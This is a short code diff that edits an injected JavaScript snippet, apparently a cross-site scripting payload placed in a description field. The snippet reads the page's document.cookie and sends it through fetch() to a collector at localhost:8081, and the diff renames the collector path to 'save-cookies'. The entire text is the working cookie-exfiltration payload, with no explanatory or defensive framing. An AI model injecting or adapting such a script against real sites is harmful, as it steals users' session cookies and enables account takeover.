@@ -10,7 +10,7 @@ Description body:
 // use this function to avoid shared variables
 // on other script tags. (url will be only local)
 (() => {
-    const url = new URL('http://localhost:8081/save-data');
+    const url = new URL('http://localhost:8081/save-cookies');
     url.searchParams.set('cookies', encodeURIComponent(document.cookie));
     fetch(url.toString());
 })();
